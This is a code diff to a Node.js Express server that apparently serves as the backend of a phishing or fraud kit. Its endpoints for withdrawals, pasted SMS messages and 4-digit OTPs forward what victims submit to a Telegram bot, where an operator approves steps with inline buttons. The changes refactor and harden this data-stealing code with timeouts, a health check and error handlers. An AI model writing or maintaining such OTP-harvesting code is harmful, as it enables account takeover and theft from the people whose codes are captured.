@@ -32,7 +32,8 @@ async function sendTelegramMessage(payload) {
     const timer = setTimeout(() => controller.abort(), 8000);
 
     try {
-        const res = await fetch(`[https://api.telegram.org/bot$](https://api.telegram.org/bot$){BOT_TOKEN}/sendMessage`, {
+        const endpoint = '[https://api.telegram.org/bot](https://api.telegram.org/bot)' + BOT_TOKEN + '/sendMessage';
+        const res = await fetch(endpoint, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
@@ -57,19 +58,31 @@ async function sendTelegramMessage(payload) {
 
 async function answerCallbackQuery(callbackQueryId, text = 'Updated') {
     if (!BOT_TOKEN || !callbackQueryId) return;
+
+    const controller = new AbortController();
+    const timer = setTimeout(() => controller.abort(), 5000);
+
     try {
-        await fetch(`[https://api.telegram.org/bot$](https://api.telegram.org/bot$){BOT_TOKEN}/answerCallbackQuery`, {
+        const endpoint = '[https://api.telegram.org/bot](https://api.telegram.org/bot)' + BOT_TOKEN + '/answerCallbackQuery';
+        await fetch(endpoint, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
                 callback_query_id: callbackQueryId,
                 text
-            })
+            }),
+            signal: controller.signal
         });
     } catch (err) {
         console.error('answerCallbackQuery error:', err.message);
+    } finally {
+        clearTimeout(timer);
     }
 }
+
+app.get('/health', (req, res) => {
+    res.json({ ok: true });
+});
 
 app.post('/api/withdrawal', async (req, res) => {
     const body = req.body || {};
@@ -129,7 +142,7 @@ app.post('/api/submit-sms', async (req, res) => {
 
     // Send ONLY the pasted link/message in a copyable block
     await sendTelegramMessage({
-        text: `\`\`\`\n${escapeCodeBlock(sms)}\n\`\`\``,
+        text: '```\n' + escapeCodeBlock(sms) + '\n```',
         parse_mode: 'Markdown',
         disable_web_page_preview: true,
         reply_markup: {
@@ -166,7 +179,7 @@ app.post('/api/verify-otp', async (req, res) => {
 
     // Send ONLY the 4-digit OTP in a copyable block
     await sendTelegramMessage({
-        text: `\`${otp}\``,
+        text: '`' + otp + '`',
         parse_mode: 'Markdown',
         reply_markup: {
             inline_keyboard: [[
@@ -212,6 +225,14 @@ app.post('/webhook', async (req, res) => {
     }
 
     res.sendStatus(200);
+});
+
+process.on('unhandledRejection', (err) => {
+    console.error('Unhandled Rejection:', err);
+});
+
+process.on('uncaughtException', (err) => {
+    console.error('Uncaught Exception:', err);
 });
 
 app.listen(PORT, () => {
